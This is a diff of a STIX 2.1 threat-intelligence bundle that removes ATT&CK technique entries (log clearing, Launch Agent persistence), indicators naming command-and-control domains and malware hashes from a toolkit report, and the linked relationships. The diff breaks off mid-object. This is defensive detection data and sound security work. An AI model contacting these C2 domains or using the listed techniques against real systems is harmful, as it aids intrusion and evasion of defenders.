@@ -1,6 +1,6 @@
 {
   "type": "bundle",
-  "id": "bundle--c18b3e6d-5336-5a3d-931e-186be633262f",
+  "id": "bundle--023e0be9-72a5-57c9-b906-d39125395e0b",
   "objects": [
     {
       "type": "attack-pattern",
@@ -1509,22 +1509,6 @@
     {
       "type": "attack-pattern",
       "spec_version": "2.1",
-      "id": "attack-pattern--8b785ea3-4710-52c5-9958-733ad0741ae2",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "Clear Linux or Mac System Logs",
-      "external_references": [
-        {
-          "source_name": "mitre-attack",
-          "external_id": "T1070.002",
-          "url": "https://attack.mitre.org/techniques/T1070/002"
-        }
-      ]
-    },
-    {
-      "type": "attack-pattern",
-      "spec_version": "2.1",
       "id": "attack-pattern--8df7c6e5-4469-57e1-a545-a77f834909e3",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -2207,22 +2191,6 @@
           "source_name": "mitre-attack",
           "external_id": "T1036.005",
           "url": "https://attack.mitre.org/techniques/T1036/005"
-        }
-      ]
-    },
-    {
-      "type": "attack-pattern",
-      "spec_version": "2.1",
-      "id": "attack-pattern--cb67b622-7ef3-5058-b4b3-a90f5a7a9077",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "name": "Launch Agent",
-      "external_references": [
-        {
-          "source_name": "mitre-attack",
-          "external_id": "T1543.001",
-          "url": "https://attack.mitre.org/techniques/T1543/001"
         }
       ]
     },
@@ -3309,19 +3277,6 @@
     {
       "type": "indicator",
       "spec_version": "2.1",
-      "id": "indicator--58f34e99-db91-5f58-90b2-4951df243df6",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "domain: img.darklights.store",
-      "description": "C2 domain observed in toolkit",
-      "pattern": "[domain-name:value = 'img.darklights.store']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
       "id": "indicator--598af417-3eb9-596e-ab57-8b1c74db08a8",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-13T11:00:36.000Z",
@@ -3582,19 +3537,6 @@
     {
       "type": "indicator",
       "spec_version": "2.1",
-      "id": "indicator--85a2b274-69ce-5743-8016-59fb0cea134d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "domain: img.worksongo.store",
-      "description": "C2 domain observed in toolkit",
-      "pattern": "[domain-name:value = 'img.worksongo.store']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
       "id": "indicator--864c19cb-30d5-5bb3-ab6f-2f4b5944a5e9",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-16T13:01:43.000Z",
@@ -3656,19 +3598,6 @@
       "pattern": "[domain-name:value = 'krybieodq754vlwufrsuxaswxb5zpxyibaawmed2jaduoz2e5m56hmid.onion']",
       "pattern_type": "stix",
       "valid_from": "2026-09-13T21:17:50.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
-      "id": "indicator--927f6a7f-75ad-5509-9635-aa399d7f0e47",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "hash_sha256: 72e70936f0dbe459142a1d867617c35f8d0cce5d18c6a49e1090a2a5adc8e558",
-      "description": "Malicious toolkit file/implant",
-      "pattern": "[file:hashes.'SHA-256' = '72e70936f0dbe459142a1d867617c35f8d0cce5d18c6a49e1090a2a5adc8e558']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
     },
     {
       "type": "indicator",
@@ -3790,19 +3719,6 @@
     {
       "type": "indicator",
       "spec_version": "2.1",
-      "id": "indicator--ada71166-7ef7-5d1d-bda1-2d9553186bd4",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "hash_sha256: 4bb923eb040aa13ca8fd409c31ee4729c60ddff32e350efe1c5a4a9168a065f5",
-      "description": "Malicious toolkit file/implant",
-      "pattern": "[file:hashes.'SHA-256' = '4bb923eb040aa13ca8fd409c31ee4729c60ddff32e350efe1c5a4a9168a065f5']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
       "id": "indicator--b1946b8a-e494-54bf-ae39-06e04d6eeff5",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-11T08:29:40.000Z",
@@ -3838,19 +3754,6 @@
       "pattern": "[domain-name:value = 'api.cohere.ai']",
       "pattern_type": "stix",
       "valid_from": "2026-09-18T19:04:04.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
-      "id": "indicator--b6e65d50-e96e-5c19-8a7b-7deeb2c8196d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "domain: img.responsive.pstatic.autos",
-      "description": "C2 domain observed in toolkit",
-      "pattern": "[domain-name:value = 'img.responsive.pstatic.autos']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
     },
     {
       "type": "indicator",
@@ -4128,19 +4031,6 @@
     {
       "type": "indicator",
       "spec_version": "2.1",
-      "id": "indicator--d4f24828-7adf-55fb-a26b-43ecc1a75f48",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "domain: img.socialteams.store",
-      "description": "C2 domain observed in toolkit",
-      "pattern": "[domain-name:value = 'img.socialteams.store']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
       "id": "indicator--d6ac259c-1dc2-53ee-9668-c55d7c133ab2",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-21T06:16:05.000Z",
@@ -4258,19 +4148,6 @@
     {
       "type": "indicator",
       "spec_version": "2.1",
-      "id": "indicator--ddd2f9e8-aac8-539d-8457-2d3019295a1e",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "domain: img.monderhouse.space",
-      "description": "C2 domain observed in toolkit",
-      "pattern": "[domain-name:value = 'img.monderhouse.space']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
       "id": "indicator--dece91c5-1ece-5970-a65c-93a06921e65c",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-18T19:04:04.000Z",
@@ -4345,19 +4222,6 @@
       "pattern": "[domain-name:value = 'api.anthropic.com']",
       "pattern_type": "stix",
       "valid_from": "2026-09-22T14:01:44.000Z"
-    },
-    {
-      "type": "indicator",
-      "spec_version": "2.1",
-      "id": "indicator--edb982c6-754e-52d4-9281-74adca5089e1",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "name": "domain: img.smartnords.site",
-      "description": "C2 domain observed in toolkit",
-      "pattern": "[domain-name:value = 'img.smartnords.site']",
-      "pattern_type": "stix",
-      "valid_from": "2026-09-04T15:44:32.000Z"
     },
     {
       "type": "indicator",
@@ -6482,17 +6346,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--0d243ef8-bd51-5e9f-90c4-d097c65052da",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--927f6a7f-75ad-5509-9635-aa399d7f0e47"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--0d48b809-e0e0-54eb-aab2-c3fef26f018f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -6709,28 +6562,6 @@
       "relationship_type": "uses",
       "source_ref": "report--cfe385e0-0093-56ad-981d-1030a1ae9eb5",
       "target_ref": "attack-pattern--0430c6d1-8cfb-5747-9d15-4549f2ef9669"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--0f89b7af-2b21-505e-a1db-640bbd453226",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "attack-pattern--8b785ea3-4710-52c5-9958-733ad0741ae2"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--0f9a7788-0207-501b-9135-79f17d720178",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:32:13.000Z",
-      "modified": "2026-09-04T15:32:13.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--f5e6cb96-d5ee-5525-ab59-33dc0739bad7",
-      "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
     },
     {
       "type": "relationship",
@@ -7237,17 +7068,6 @@
       "relationship_type": "has",
       "source_ref": "software--4d088aa4-5c5d-5f89-a030-4b319807f52c",
       "target_ref": "vulnerability--755c3dcf-2017-5c3d-ab24-de863436abb1"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--133f7b28-5922-5761-9838-ed63dae3aa29",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--d4f24828-7adf-55fb-a26b-43ecc1a75f48"
     },
     {
       "type": "relationship",
@@ -10453,17 +10273,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--27d200a6-8789-59b1-8275-0133b04bfb8d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--e852b11e-71b9-587b-803e-567194a68258",
-      "target_ref": "vulnerability--1542a8eb-6d43-56eb-91a6-15fd65dfda2e"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--27defb1c-484d-55cb-acf2-c12944e85795",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -11938,17 +11747,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--300cb39f-caea-5792-badb-4530983c2811",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:48.000Z",
-      "modified": "2026-09-04T15:31:48.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--22dca7d3-e1c5-5a26-a2e9-01ba0db38db7",
-      "target_ref": "attack-pattern--745c9492-77e4-5572-9132-308959464536"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--302575ba-8d8a-596c-a2a5-48c487152ce8",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-20T18:22:47.000Z",
@@ -12121,17 +11919,6 @@
       "relationship_type": "uses",
       "source_ref": "report--ed06ff80-4a6d-5aba-bbfc-55f79bcc97f7",
       "target_ref": "attack-pattern--67193ec2-dec7-586e-a385-cc0f1baa8526"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--310f23f5-8db9-5218-a215-c51fff1bdc9d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--6745ba76-9ae3-5d19-b95f-52de4cd35b54",
-      "target_ref": "vulnerability--ff236c46-f26b-5271-a15f-e1b68eaf058c"
     },
     {
       "type": "relationship",
@@ -12495,17 +12282,6 @@
       "relationship_type": "uses",
       "source_ref": "report--bebec25d-b4d5-509a-9d73-a5d3be562724",
       "target_ref": "attack-pattern--e6e63efe-42b5-57bd-b4b7-a8415ab979eb"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--33ef80a2-3bdd-53f7-9c00-d707c7adab2d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--b6e65d50-e96e-5c19-8a7b-7deeb2c8196d"
     },
     {
       "type": "relationship",
@@ -14512,17 +14288,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--422dd9c0-4ac2-52d7-8731-5ae407a0336e",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--85a2b274-69ce-5743-8016-59fb0cea134d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--424b3608-3a5c-5adb-b074-23788ddd7b2f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -15821,17 +15586,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--4b0c5c2e-44e5-5715-b2ee-619b4f30e55a",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "attack-pattern--a03365ac-fb7d-5f47-ba26-05523ae6a75a"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--4b266fcf-e2b7-5d95-ac75-b1a239f8d60a",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-09T19:01:56.000Z",
@@ -15938,17 +15692,6 @@
       "relationship_type": "has",
       "source_ref": "software--91430193-cca2-5ff3-b18d-9dc077502eef",
       "target_ref": "vulnerability--ba96757e-91ab-504c-ac2f-d6f62d03940d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--4c58c04c-8360-54d5-a750-a108782a6c2d",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--58f34e99-db91-5f58-90b2-4951df243df6"
     },
     {
       "type": "relationship",
@@ -17405,17 +17148,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--567b5882-c155-5585-9e1b-cba775e658c5",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:32:13.000Z",
-      "modified": "2026-09-04T15:32:13.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--f5e6cb96-d5ee-5525-ab59-33dc0739bad7",
-      "target_ref": "attack-pattern--3866e24b-251c-5409-b390-26f7184d1897"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--5696ef3f-c3bc-5e02-bc4c-8e593dec7bb6",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -17423,17 +17155,6 @@
       "relationship_type": "has",
       "source_ref": "software--73b30dff-2ee0-5132-b58d-e8ec15322688",
       "target_ref": "vulnerability--39fe7efa-8761-50d1-9122-86da3e8a6037"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--56a97bc7-24ec-5ff5-ac18-4327fd0c94e9",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:48.000Z",
-      "modified": "2026-09-04T15:31:48.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--22dca7d3-e1c5-5a26-a2e9-01ba0db38db7",
-      "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
     },
     {
       "type": "relationship",
@@ -17686,17 +17407,6 @@
       "modified": "2026-09-20T14:07:12.000Z",
       "relationship_type": "uses",
       "source_ref": "report--21229a3c-d74e-585c-95a0-99bd0b02c680",
-      "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--590403c9-3a75-5793-8758-ea09850e636f",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:30:50.000Z",
-      "modified": "2026-09-04T15:30:50.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--a32d29ac-cfb3-5fac-ac3b-de20af0f98c6",
       "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
     },
     {
@@ -18336,17 +18046,6 @@
       "relationship_type": "uses",
       "source_ref": "report--704f4159-406a-5d2a-9308-8f00c39f1795",
       "target_ref": "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--5ce51254-1be2-5bab-b04b-a31fc853b57c",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--33e30197-ce5d-5daf-bd1e-8fad9a7b62a6",
-      "target_ref": "vulnerability--b73ec216-abd1-5621-9de9-15f1ecfb88fa"
     },
     {
       "type": "relationship",
@@ -21552,17 +21251,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--732295b7-8ce1-5294-8d0d-219135be3c77",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:16.000Z",
-      "modified": "2026-09-04T15:31:16.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--ef90cea3-2538-579a-9885-68c16c656b1d",
-      "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--733379f7-9d15-5bc5-a3c2-42d158159c1f",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -23752,17 +23440,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--8190fd1b-6d14-5bfb-8fea-62dd2bbda0a5",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--edb982c6-754e-52d4-9281-74adca5089e1"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--819e7a73-a2cf-5cf3-8a3f-979588ceafb7",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-12T17:50:38.000Z",
@@ -24654,17 +24331,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--8764552f-3353-5024-8aac-6eb570c10f21",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--e22125a3-1885-5738-a11a-47aeae5a6237",
-      "target_ref": "vulnerability--960e0804-0f6d-557d-becd-00f6651e918d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--8793d5ae-c0bb-53ca-ba31-20445249edb5",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-24T10:46:42.000Z",
@@ -24672,17 +24338,6 @@
       "relationship_type": "uses",
       "source_ref": "report--31f68760-5e27-5541-afa2-b6526ba476d4",
       "target_ref": "attack-pattern--3dd3accc-f54c-5fb7-acd3-17fd9651741c"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--879eef1d-5ab0-5e86-b20a-8d74c6048163",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:58.000Z",
-      "modified": "2026-09-04T15:31:58.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--508d2474-08b4-5d85-9434-d80d24bb8413",
-      "target_ref": "attack-pattern--fe1e140b-0e35-5f0d-a990-f0c9146cacb3"
     },
     {
       "type": "relationship",
@@ -26128,17 +25783,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--91f07d5b-6c49-59d3-a5e9-dca8e6083bac",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "indicator--ada71166-7ef7-5d1d-bda1-2d9553186bd4"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--91f39fed-690d-592e-8d0e-d69671f30a83",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -27026,17 +26670,6 @@
       "relationship_type": "has",
       "source_ref": "software--ef659029-1b4d-55e6-9374-d3558addb96b",
       "target_ref": "vulnerability--b972eb16-0c3e-594b-88e6-87ef16a7b4e3"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--97a34346-2921-5494-8825-0caa2387a992",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:30:57.000Z",
-      "modified": "2026-09-04T15:30:57.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--730224ab-175d-5abf-9cf8-f38fc6c0b4cc",
-      "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
     },
     {
       "type": "relationship",
@@ -28273,17 +27906,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--9fe17101-0436-562c-9233-b1a7206c4425",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:40.000Z",
-      "modified": "2026-09-04T15:31:40.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--722c8a0c-e861-5d11-8b7e-64755c210ab8",
-      "target_ref": "attack-pattern--dba05e09-3e54-51b6-af3e-58644b62ad7d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--9ff57f1a-5b38-575a-b1c1-a1d16814cd57",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -28515,17 +28137,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--a1291db9-98d4-52b1-9df7-d92ba2662168",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:44:32.000Z",
-      "modified": "2026-09-04T15:44:32.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--e49b7669-5a08-5e98-bf71-c73b279812e5",
-      "target_ref": "attack-pattern--3fc83c04-d94a-5ca3-9a9d-a73dbc36e527"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--a1465d18-f08a-5f08-a869-0739e3b0d7c7",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-11T08:29:40.000Z",
@@ -28709,17 +28320,6 @@
       "relationship_type": "has",
       "source_ref": "software--805f614d-f3aa-54a2-8dfa-afbe9a262d72",
       "target_ref": "vulnerability--6ea0109a-ed79-5d88-873e-ead297c6290f"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--a28d9d3a-e1b2-5534-a226-80ae96caf1d6",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2026-09-04T15:31:58.000Z",
-      "modified": "2026-09-04T15:31:58.000Z",
-      "relationship_type": "uses",
-      "source_ref": "report--508d2474-08b4-5d85-9434-d80d24bb8413",
-      "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
     },
     {
       "type": "relationship",
@@ -31012,17 +30612,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--b17b1f1f-d4f8-5cf3-853c-6d2745b946fa",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--935e7384-53c9-5377-b0b0-ec8f48492c00",
-      "target_ref": "vulnerability--894f3bf0-f58c-5619-a13a-b592b5822592"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--b18cfea2-53aa-5e91-bf5b-ddb5ae98c181",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2026-09-23T19:56:36.000Z",
@@ -31349,17 +30938,6 @@
       "relationship_type": "uses",
       "source_ref": "report--9946ccf6-ab35-565c-b92f-3893036ad414",
       "target_ref": "attack-pattern--03c83a54-7fcd-5e1a-99d5-88d0bbd8fb19"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--b34294a2-0e38-59e5-9f91-e3fd4444375f",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--a21f2152-d6d5-584f-8b5c-554b968f496b",
-      "target_ref": "vulnerability--2e8d7516-3be9-5f38-9595-d2a89e90e927"
     },
     {
       "type": "relationship",
@@ -32299,17 +31877,6 @@
     {
       "type": "relationship",
       "spec_version": "2.1",
-      "id": "relationship--baab6fdd-a36d-50db-bf74-2c01feb6b13c",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
-      "created": "2025-01-01T00:00:00.000Z",
-      "modified": "2025-01-01T00:00:00.000Z",
-      "relationship_type": "has",
-      "source_ref": "software--fc83ce77-5a7a-546b-938a-2e0f93c8622f",
-      "target_ref": "vulnerability--a8c53819-4663-528f-8e95-5d2462449a19"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
       "id": "relationship--bac6c08e-af2d-5288-b590-cada3ca3258d",
       "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
       "created": "2025-01-01T00:00:00.000Z",
@@ -32460,17 +32027,6 @@
       "relationship_type": "uses",
       "source_ref": "report--637f6c8e-09ff-5868-b958-1833ab6b2991",
       "target_ref": "attack-pattern--2e4d9280-53f9-5f98-9c79-9970f1080b3d"
-    },
-    {
-      "type": "relationship",
-      "spec_version": "2.1",
-      "id": "relationship--bbd7bda0-fa0a-59bc-96e6-921729b2b09e",
-      "created_by_ref": "identity--08adab07-f58c-527d-9c31-5fab939b0d7f",
